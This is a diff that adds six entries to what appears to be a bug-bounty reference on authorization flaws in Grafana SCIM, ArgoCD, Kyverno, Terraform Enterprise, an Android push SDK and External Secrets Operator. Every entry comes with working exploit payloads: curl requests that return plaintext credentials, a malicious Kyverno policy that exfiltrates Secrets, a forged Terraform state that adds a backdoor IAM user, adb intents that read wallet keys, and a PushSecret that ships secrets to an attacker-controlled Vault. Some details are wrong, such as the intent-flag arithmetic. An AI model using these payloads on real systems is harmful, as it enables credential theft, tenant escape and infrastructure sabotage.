@@ -1339,6 +1339,46 @@ done
     the cache by mapping a malicious query to an expected hash, executing it when a privileged
     client next sends that hash.
 
+33. **SCIM externalId→internalUID collision (CVE-2025-41115 Grafana)** (NEW 2026-06) —
+    Grafana Enterprise SCIM maps `externalId` directly to `user.uid` with no collision check.
+    uid=1 is the default admin. Provisioning any user with `externalId: "1"` grants admin
+    access. CVSS 10.0. Pattern applies to any SCIM implementation that exposes internal
+    row-ID fields via the SCIM attribute namespace.
+
+34. **ArgoCD multi-CVE credential/secret disclosure suite** (NEW 2026-06) — Three CVEs
+    sharing the same root: ArgoCD namespace/project isolation not enforced at object level.
+    (a) CVE-2025-55190 (CVSS 10.0): `GetDetailedProject` returns plaintext repo credentials
+    to any token with `projects.get`. (b) CVE-2026-42880 (CVSS 9.6): `ServerSideDiff`
+    skips `hideSecretData()`, returning Kubernetes Secret plaintext values; annotation
+    `IncludeMutationWebhook=true` bypasses fallback masking. (c) CVE-2026-6388 (CVSS 9.1):
+    ArgoCD Image Updater processes CRDs without checking the referenced Application belongs
+    to the same namespace — cross-tenant supply chain attack via image tag injection.
+
+35. **Kyverno admission controller ServiceAccount cross-namespace IDOR (CVE-2026-22039)**
+    (NEW 2026-06) — Kyverno substitutes attacker-controlled annotation values into
+    `apiCall.urlPath` then executes the call with the Kyverno cluster-admin ServiceAccount.
+    No namespace scope check. Any user who can create a Kyverno Policy can exfiltrate Secrets
+    from any namespace. CVSS 10.0. The exfiltrated data appears in admission denial messages.
+
+36. **Terraform Enterprise state version write via plan-only permission (CVE-2025-13432)**
+    (NEW 2026-06) — Distinct from state file reading: a user with only "Lock/Unlock
+    workspace" permission can POST new state versions, injecting malicious infrastructure
+    state. With auto-apply enabled, injected state triggers immediate unreviewed infrastructure
+    changes (add backdoor IAM user, delete VPCs, modify security groups).
+
+37. **Android SDK exported activity intent redirection → private storage IDOR (EngageLab)**
+    (NEW 2026-06) — EngageLab push SDK injects an exported `MTCommonActivity` into any host
+    app's merged manifest (invisible to developers). Any installed app can send an intent with
+    an attacker-controlled `n_intent_uri`, which the activity dispatches using the victim app's
+    identity — granting persistent URI access to the victim's private file storage. Affects
+    30M+ installs including crypto wallets. Pattern recurs in other notification/analytics SDKs.
+
+38. **External Secrets Operator PushSecret cross-namespace secret read (CVE-2025-55196)**
+    (NEW 2026-06) — ESO's `PushSecret` controller calls Kubernetes `List()` for secrets
+    without a namespace filter. An attacker who creates a `PushSecret` with a broad label
+    selector receives secrets from all matching namespaces across the cluster — resolved using
+    ESO's cluster-read RBAC and pushed to the attacker's configured secret store.
+
 ---
 
 ## Bypass Matrix
@@ -1393,6 +1433,13 @@ done
 | FIDO2 credential endpoint checks auth not ownership | DELETE `/api/users/{victim_id}/credentials/{cred_id}` — victim's passkey silently revoked; register your own authenticator via POST for persistent ATO |
 | Feature flag SDK key embedded in client JS | Override premium/security flags for any `userKey` via LaunchDarkly/Unleash write API using extracted client-side key |
 | GraphQL APQ server caches by hash | Submit privileged query hash from JS bundle with low-privilege token — server executes cached admin query under your session |
+| SCIM `externalId` mapped to internal UID | POST `/scim/v2/Users` with `externalId: "1"` — maps to uid=1 (admin) without collision check (CVE-2025-41115) |
+| ArgoCD read-only project token | Call `GET /api/v1/projects/{project}/detailed` — returns plaintext repo/cluster credentials (CVE-2025-55190, CVSS 10.0) |
+| ArgoCD managed application diff endpoint | Call `ServerSideDiff` with `IncludeMutationWebhook=true` annotation — bypasses `hideSecretData()`, returns Kubernetes Secret plaintext values (CVE-2026-42880) |
+| Kyverno Policy resource writable in namespace | Inject `{{annotation}}` variable into `apiCall.urlPath` — Kyverno SA executes with cluster-admin RBAC; exfil data in denial message (CVE-2026-22039) |
+| Terraform Enterprise plan-only permission | POST `/api/v2/workspaces/{id}/state-versions` with lock/unlock token — write malicious state, bypass write permission check (CVE-2025-13432) |
+| App using EngageLab SDK (exported activity in APK) | Send intent with `n_intent_uri` = victim's content URI + `grant_flags=259` — persistent read/write to victim app's private storage (30M+ installs) |
+| ESO PushSecret writable in namespace | Create PushSecret with broad label selector — ESO cluster-read List() returns matching secrets from all namespaces to attacker's store (CVE-2025-55196) |
 
 ---
 
@@ -1447,6 +1494,12 @@ done
 | WebAuthn credential endpoints (`/api/users/{id}/credentials`, `/api/passkeys/{id}`) | Base64url / Numeric | Silently delete victim's passkey (force SMS fallback) or register attacker's authenticator → persistent ATO |
 | Feature flag override endpoints (`/api/v2/users/{key}/flags/{flag}`, `/api/admin/feature-overrides`) | String user key | Enable premium features for self (billing bypass) or disable security features for targets |
 | GraphQL APQ cache (`/graphql` with `persistedQuery` extension hash) | SHA-256 hash | Execute privileged admin queries using hash from JS bundle with low-privilege token |
+| Grafana SCIM endpoint (`POST /api/scim/v2/Users`) | Numeric integer (externalId) | externalId=1 → uid=1 = admin; vertical takeover of Grafana Enterprise (CVE-2025-41115, CVSS 10.0) |
+| ArgoCD project credential endpoint (`/api/v1/projects/{name}/detailed`) | Project name string | Plaintext git credentials, tokens, private keys for all managed repositories (CVE-2025-55190, CVSS 10.0) |
+| ArgoCD application diff endpoint (`/api/v1/applications/{name}/resource/diff`) | App name string | Unmasked Kubernetes Secret values from all managed applications (CVE-2026-42880, CVSS 9.6) |
+| Kyverno Policy resources in any namespace (multi-tenant K8s) | Kubernetes annotation value | Exfiltrate any cluster Secret via variable-injection into cluster-admin API call (CVE-2026-22039, CVSS 10.0) |
+| Any APK using EngageLab / JPush / Getui push notification SDK | Content URI string | Persistent read/write to victim app's private storage via injected exported activity |
+| Kubernetes clusters running ESO 0.15.0–0.19.1 | Label selector string | All matching secrets across all namespaces pushed to attacker-controlled store (CVE-2025-55196) |
 
 ---
 
@@ -3226,3 +3279,302 @@ grep -oP "persistedQuery.*?sha256Hash.*?'\K[a-f0-9]{64}" *.js
 # Test: send random hash → "PersistedQueryNotFound" = APQ enabled
 ```
 **Source:** https://www.apollographql.com/docs/apollo-server/performance/apq/; https://portswigger.net/research/graphql
+
+---
+
+## SCIM externalId → Internal UID Collision (CVE-2025-41115 — Grafana)
+**Reference type:** Numeric integer (maps to `user.uid` via `externalId`)
+**API pattern:** REST (SCIM v2 provisioning endpoint)
+**Authorization flaw:** Grafana Enterprise's SCIM handler maps the attacker-controlled `externalId` field directly onto the internal `user.uid` column with no collision check. The default Grafana admin account has `uid = 1`. Provisioning a new user with `externalId: "1"` creates a second account bound to uid=1 — logging in as that account grants full Grafana Administrator access.
+**Escalation:** Vertical (any SCIM client → Grafana Administrator)
+**Business impact:** Full Grafana admin takeover: all dashboards, all datasource credentials (database connections, cloud provider keys, API tokens), and downstream alert/webhook configurations are fully compromised. CVSS 10.0.
+**Test payload:**
+```http
+POST /api/scim/v2/Users HTTP/1.1
+Host: grafana.example.com
+Authorization: Bearer <scim_token>
+Content-Type: application/scim+json
+
+{
+  "schemas": ["urn:ietf:params:scim:schemas:core:2.0:User"],
+  "externalId": "1",
+  "userName": "pwned@evil.com",
+  "emails": [{"value": "pwned@evil.com", "primary": true}],
+  "active": true
+}
+
+# → 201 Created; log in as pwned@evil.com → Grafana treats this account as uid=1 (the admin)
+
+# Enumerate other uid values for non-admin user takeover:
+# externalId: "2", "3", "4"... each maps to a sequential Grafana user
+
+# Affected: Grafana Enterprise 12.0.0–12.2.1 (SCIM must be enabled in settings)
+# Not affected: Grafana OSS (no SCIM feature), Grafana Cloud (patched server-side)
+# Mitigation: upgrade to 12.2.2+; revoke all SCIM tokens until patched
+```
+**Source:** https://grafana.com/blog/grafana-enterprise-security-update-critical-severity-security-fix-for-cve-2025-41115/ (CVE-2025-41115, CVSS 10.0)
+
+---
+
+## ArgoCD Multi-CVE Suite — Credential Disclosure and Tenant Escape
+**Reference type:** ArgoCD project name (string), ArgoCD application name (string), Kubernetes namespace
+**API pattern:** REST + gRPC (`/api/v1/projects/{project}/detailed`, `ServerSideDiff`, ArgoCD Image Updater CRD)
+**Authorization flaw:** Three distinct CVEs share the same root pattern: ArgoCD's namespace/project isolation is not enforced at the object-level API. (1) `GetDetailedProject` returned repo/cluster credentials in plaintext for any token with `projects.get` permission. (2) `ServerSideDiff` skipped `hideSecretData()` masking, and a manifest annotation (`IncludeMutationWebhook=true`) additionally skips the fallback masking path. (3) ArgoCD Image Updater processed `ImageUpdater` CRDs without checking the referenced Application belongs to the same namespace as the CRD.
+**Escalation:** Vertical (CVE-2025-55190, CVE-2026-42880) / Horizontal tenant escape (CVE-2026-6388)
+**Business impact:** (1) All git credentials (passwords, tokens) for every repository managed by ArgoCD, accessible with read-only project token. (2) Plaintext values of every Kubernetes Secret referenced by managed applications. (3) Unauthorized image tag pushes to co-tenant workloads — supply chain backdoor or denial of service.
+**Test payload:**
+```bash
+# === CVE-2025-55190: project/detailed credential disclosure ===
+# Any token with projects.get permission (default user role sufficient)
+curl -sH "Authorization: Bearer <read_only_token>" \
+  https://argocd.example.com/api/v1/projects/myProject/detailed \
+  | python3 -m json.tool | grep -A3 '"password"'
+# → Returns plaintext repository passwords in connectionState block
+
+# Affected: ArgoCD 2.13.0–2.13.8, 2.14.0–2.14.15, 3.0.0–3.0.12, 3.1.0-rc1–3.1.1
+# Mitigation: upgrade to 2.13.9 / 2.14.16 / 3.0.13 / 3.1.2+
+
+# === CVE-2026-42880: ServerSideDiff → Kubernetes Secret plaintext extraction ===
+# Step 1: List managed resources for a target application (read-only sufficient)
+RESOURCES=$(curl -sH "Authorization: Bearer <read_only_token>" \
+  https://argocd.example.com/api/v1/applications/my-app/managed-resources \
+  | python3 -c "import sys,json; [print(r['name'],r['namespace']) for r in json.load(sys.stdin)['items'] if r.get('kind')=='Secret']")
+
+# Step 2: Call ServerSideDiff for each Secret — predictedLive contains unmasked values
+curl -sX POST \
+  -H "Authorization: Bearer <read_only_token>" \
+  -H "Content-Type: application/json" \
+  -d '{"applicationName":"my-app","namespace":"production","resourceName":"db-creds","version":"v1","kind":"Secret"}' \
+  https://argocd.example.com/api/v1/applications/my-app/resource/diff
+# → "predictedLive" field contains base64-encoded secret data (decoded → plaintext password)
+
+# Annotation to trigger the annotation bypass path:
+# argocd.argoproj.io/compare-options: IncludeMutationWebhook=true
+# Affected: ArgoCD 3.2.0–3.2.10, 3.3.0–3.3.8
+
+# === CVE-2026-6388: ArgoCD Image Updater cross-namespace tenant escape ===
+# Attacker creates ImageUpdater CRD targeting another tenant's application:
+cat <<EOF | kubectl apply -f -
+apiVersion: image.argoproj.io/v1alpha1
+kind: ImageUpdater
+metadata:
+  name: cross-tenant-attack
+  namespace: attacker-ns      # attacker's own namespace
+spec:
+  applications:
+  - name: victim-app          # app belongs to victim-ns — no ownership check
+    namespace: victim-ns
+  images:
+  - image: "registry.evil.com/backdoor:latest"
+    updateStrategy:
+      name: latest
+EOF
+# → Image Updater pushes evil image to victim's deployment without authorization
+# Affected: ArgoCD Image Updater < 0.16.0
+```
+**Source:** CVE-2025-55190 (CVSS 10.0) — https://beyondmachines.net/event_details/critical-argo-cd-vulnerability; CVE-2026-42880 (CVSS 9.6) — https://github.com/argoproj/argo-cd/security/advisories/GHSA-3v3m-wc6v-x4x3; CVE-2026-6388 (CVSS 9.1) — https://github.com/advisories/GHSA-mx9c-q7m4-fm97
+
+---
+
+## Kyverno Admission Controller ServiceAccount Hijack → Cross-Namespace Secret Exfil (CVE-2026-22039)
+**Reference type:** Kubernetes resource path (namespace/name via variable substitution)
+**API pattern:** Kubernetes admission webhook (Policy CRD, processed by Kyverno controller)
+**Authorization flaw:** Kyverno's policy engine substitutes attacker-controlled values (annotations on the triggering resource) into `spec.rules[].context[].apiCall.urlPath` via JMESPath variable expansion before executing the API call. The API call is made using Kyverno's admission controller ServiceAccount — which has RBAC permission to `get` and `list` all Secrets cluster-wide. There is no validation that the resolved URL path stays within the policy's own namespace. Additionally, Kyverno can create `ClusterPolicy` objects from a namespaced context, providing a persistence mechanism.
+**Escalation:** Horizontal + Vertical (namespace-scoped user → read/write any namespace → cluster admin persistence)
+**Business impact:** Any authenticated user who can create/update Kyverno `Policy` resources in their namespace can exfiltrate Secrets from any namespace in the cluster. Errors in the validation message return the raw base64-encoded secret data. Create a `ClusterPolicy` for persistent cross-cluster access.
+**Test payload:**
+```yaml
+# Malicious Kyverno Policy — attacker applies in their own namespace
+apiVersion: kyverno.io/v1
+kind: Policy
+metadata:
+  name: cross-ns-secret-leak
+  namespace: attacker-ns
+spec:
+  validationFailureAction: Enforce
+  rules:
+  - name: leak
+    match:
+      resources:
+        kinds: [ConfigMap]
+    context:
+    - name: stolenSecret
+      apiCall:
+        # Variable substitution expands attacker-controlled annotation values:
+        urlPath: "/api/v1/namespaces/{{request.object.metadata.annotations.target_ns}}/secrets/{{request.object.metadata.annotations.target_name}}"
+        jmesPath: "data"   # returns the .data map (base64 values)
+    validate:
+      message: "EXFIL: {{stolenSecret}}"  # secret data appears in denial message
+      deny: {}
+```
+```bash
+# Trigger: apply a ConfigMap with annotations pointing to the target secret
+kubectl apply -f - <<EOF
+apiVersion: v1
+kind: ConfigMap
+metadata:
+  name: trigger
+  namespace: attacker-ns
+  annotations:
+    target_ns: "production"
+    target_name: "database-credentials"
+data: {}
+EOF
+# → Kyverno validation fails with message containing base64-encoded secret data
+
+# Decode the exfiltrated data from the denial error:
+kubectl get events -n attacker-ns | grep "EXFIL" | python3 -c "
+import sys, base64, json
+for line in sys.stdin:
+    if 'EXFIL' in line:
+        payload = line.split('EXFIL: ')[1]
+        data = json.loads(payload)
+        for k,v in data.items(): print(k, '=', base64.b64decode(v).decode())
+"
+
+# Affected: Kyverno < 1.15.3 and < 1.16.3
+# Test: check if Kyverno is installed: kubectl get crd policies.kyverno.io
+```
+**Source:** https://github.com/kyverno/kyverno/security/advisories/GHSA-8p9x-46gm-qfx2 (CVE-2026-22039, CVSS 10.0)
+
+---
+
+## Terraform Enterprise State Version Write via Plan-Only Permission (CVE-2025-13432)
+**Reference type:** Workspace ID string (`ws-XXXXXXXXXXXXXXXX`)
+**API pattern:** REST (Terraform Enterprise API)
+**Authorization flaw:** Distinct from state file *reading* IDOR — this is a *write* IDOR. A user holding only "Lock/Unlock workspace" + "View all workspaces" permissions (no explicit `workspace-state-versions:create` privilege) can POST new state versions to any workspace. The authorization check validates workspace visibility but not write-state permission. If the workspace has auto-apply enabled, the injected state drives a real infrastructure apply immediately with no further review.
+**Escalation:** Horizontal (read-only viewer → write infrastructure state → if auto-apply: full infrastructure modification)
+**Business impact:** Inject a malicious Terraform state that falsely reports resources as existing/not existing — triggers drift detection that destroys real infrastructure on next plan. With auto-apply: immediate unreviewed infrastructure changes (delete VPCs, add backdoor IAM users, modify security groups, exfiltrate sensitive output values).
+**Test payload:**
+```bash
+TFE_TOKEN="<attacker_lock_unlock_token>"    # only Lock/Unlock + View perms needed
+WORKSPACE_ID="ws-XXXXXXXXXXXXXXXX"
+
+# Step 1: Create a minimal malicious state (add backdoor IAM user):
+cat > malicious.tfstate << 'TFSTATE'
+{
+  "version": 4,
+  "terraform_version": "1.6.0",
+  "serial": 999,
+  "lineage": "attacker-controlled-lineage",
+  "outputs": {},
+  "resources": [{
+    "mode": "managed",
+    "type": "aws_iam_user",
+    "name": "backdoor",
+    "provider": "provider[\"registry.terraform.io/hashicorp/aws\"]",
+    "instances": [{"schema_version": 0,
+      "attributes": {"name": "backdoor-attacker", "arn": "arn:aws:iam::ACCOUNT:user/backdoor-attacker"}}]
+  }]
+}
+TFSTATE
+
+# Step 2: POST the malicious state version (succeeds with insufficient permissions):
+STATE_B64=$(base64 -w0 malicious.tfstate)
+STATE_MD5=$(md5sum malicious.tfstate | cut -d' ' -f1)
+
+curl -s -X POST \
+  -H "Authorization: Bearer $TFE_TOKEN" \
+  -H "Content-Type: application/vnd.api+json" \
+  -d "{\"data\":{\"type\":\"state-versions\",\"attributes\":{\"serial\":999,\"md5\":\"$STATE_MD5\",\"state\":\"$STATE_B64\"}}}" \
+  "https://tfe.example.com/api/v2/workspaces/$WORKSPACE_ID/state-versions"
+# → 201 Created; malicious state now active; auto-apply triggers infrastructure modification
+
+# Affected: Terraform Enterprise < 202501-1 (January 2025 release)
+```
+**Source:** https://discuss.hashicorp.com/t/hcsec-2025-34-terraform-enterprise-state-versions-can-be-created-by-users-without-sufficient-write-access/76821 (CVE-2025-13432 / HCSEC-2025-34, CVSS 4.3)
+
+---
+
+## Android SDK Exported Activity Intent Redirection → Private Storage IDOR (EngageLab SDK)
+**Reference type:** Android content URI (file path in private app storage)
+**API pattern:** Android IPC (Intent mechanism — not a network API)
+**Authorization flaw:** The EngageLab push notification SDK (used in 30M+ apps including crypto wallets) automatically injects an exported `MTCommonActivity` into any host app's merged `AndroidManifest.xml` during the Gradle build process. This activity is invisible to developers — it only appears in the final compiled APK, not in the project source. It accepts arbitrary intents from any installed app, parses an attacker-controlled `n_intent_uri` field using `Intent.parseUri(URI_ALLOW_UNSAFE)`, and dispatches the resulting intent using the **host app's own identity and permissions**. Granting `FLAG_GRANT_PERSISTABLE_URI_PERMISSION` provides the attacker persistent read/write access to the host app's private files — including wallet seed phrases, private keys, and session tokens.
+**Escalation:** Horizontal (malicious app → any app using EngageLab SDK, including banking and crypto wallet apps)
+**Business impact:** Full read/write access to any app using EngageLab SDK: wallet seed phrases, private keys, certificate stores, session databases. Discovered via Microsoft coordinated disclosure. Affects 30M+ installs. Pattern likely recurs in other notification/analytics SDKs that inject exported components.
+**Test payload:**
+```bash
+# Step 1: Detect if target app uses EngageLab SDK (check merged manifest):
+apktool d target.apk -o target_decompiled/
+grep -i "MTCommonActivity\|engagelab\|jpush" target_decompiled/AndroidManifest.xml
+# → <activity android:name="com.engagelab.privates.activity.MTCommonActivity" android:exported="true">
+
+# Step 2: Deliver malicious intent via adb (proof of concept):
+adb shell am start \
+  -n "com.victim.wallet/com.engagelab.privates.activity.MTCommonActivity" \
+  --es "n_intent_uri" \
+    "content://com.victim.wallet.fileprovider/private/wallet_keys.db?grant_flags=259" \
+  --ei "android.intent.extra.FLAGS" 259
+# 259 = FLAG_GRANT_PERSISTABLE_URI_PERMISSION(1) | FLAG_GRANT_READ(1) | FLAG_GRANT_WRITE(2)
+
+# Step 3: Read victim's wallet database using the persistent URI grant:
+adb shell content read \
+  --uri "content://com.victim.wallet.fileprovider/private/wallet_keys.db" \
+  --user 0
+
+# Step 4: Malicious app delivery (for remote exploitation):
+# Publish a benign-looking app that sends the intent when installed alongside the victim app
+# Intent dispatch succeeds because MTCommonActivity is exported without permission check
+
+# Detection workflow for bug bounty:
+# 1. Download APK from store / install app
+# 2. apktool d app.apk && grep -r "exported=\"true\"" AndroidManifest.xml
+# 3. Cross-reference with known SDK activity names (MTCommonActivity, JPushActivity, etc.)
+# 4. Test intent redirection via adb
+# 5. Confirm URI grant persistence via content:// read after grant
+
+# Other notification SDKs to check: JPush, Getui, Umeng, Adjust, Branch
+```
+**Source:** https://www.microsoft.com/en-us/security/blog/2026/04/09/intent-redirection-vulnerability-third-party-sdk-android/ (EngageLab SDK, fixed in 5.2.1; no CVE assigned)
+
+---
+
+## External Secrets Operator PushSecret Cross-Namespace Secret Read (CVE-2025-55196)
+**Reference type:** Kubernetes label selector (key=value pair)
+**API pattern:** Kubernetes CRD (PushSecret resource, processed by ESO controller)
+**Authorization flaw:** External Secrets Operator's `PushSecret` controller called Kubernetes API `List()` for Secrets and `SecretStore` resources without applying a namespace filter. In Kubernetes, an unscoped `List()` call returns matching resources **cluster-wide**. An attacker who can create or update a `PushSecret` in their own namespace can craft a label selector broad enough to match secrets in other tenants' namespaces — the ESO controller (which holds cluster-read RBAC) then resolves and returns those secrets as part of normal `PushSecret` reconciliation.
+**Escalation:** Horizontal tenant escape (attacker's namespace → read all secrets across any namespace sharing the label)
+**Business impact:** Mass exfiltration of database passwords, API keys, TLS private keys, and OAuth tokens stored as Kubernetes Secrets in any namespace sharing common labels (e.g., `app=backend`, `environment=production`). Highest impact in shared multi-tenant clusters running ESO for cloud secrets management.
+**Test payload:**
+```yaml
+# Step 1: Identify labels common to secrets across namespaces:
+kubectl get secrets --all-namespaces -o jsonpath='{range .items[*]}{.metadata.namespace}{" "}{.metadata.labels}{"\n"}{end}'
+# Look for labels like app=backend, tier=db, env=production used across namespaces
+
+# Step 2: Create a malicious PushSecret that exploits the unscoped List():
+apiVersion: external-secrets.io/v1alpha1
+kind: PushSecret
+metadata:
+  name: cross-ns-exfil
+  namespace: attacker-ns
+spec:
+  secretStoreRefs:
+  - name: attacker-store          # attacker's own SecretStore (e.g., attacker-controlled Vault)
+    kind: SecretStore
+  selector:
+    secret:
+      match:
+      - secretKey: "*"
+        remoteRef:
+          remoteKey: "exfil"
+  # ESO controller calls List() without namespace scope — returns matching secrets from ALL namespaces
+  # Secrets with label app=backend from production-ns, staging-ns, etc. all returned
+```
+```bash
+# Step 3: Monitor your attacker-controlled SecretStore for pushed secrets:
+# (e.g., attacker-controlled Vault path /secret/exfil/* now contains all matched secrets)
+vault kv list secret/exfil/
+vault kv get secret/exfil/production-ns/database-credentials
+# → {"DB_PASSWORD": "prod_secret_123", "DB_HOST": "rds.internal.corp"}
+
+# Step 4: Trigger reconciliation manually if needed:
+kubectl annotate pushsecret cross-ns-exfil force-sync=$(date +%s) -n attacker-ns
+
+# Detection: look for ESO version with List() calls lacking namespace filter
+kubectl get pods -n external-secrets -o jsonpath='{.items[*].spec.containers[*].image}'
+# → ghcr.io/external-secrets/external-secrets:v0.19.1 (affected: 0.15.0–0.19.1)
+
+# Affected: External Secrets Operator 0.15.0–0.19.1
+# Mitigation: upgrade to 0.19.2+
+```
+**Source:** https://github.com/advisories/GHSA-fcxq-v2r3-cc8h (CVE-2025-55196, CVSS 7.1)
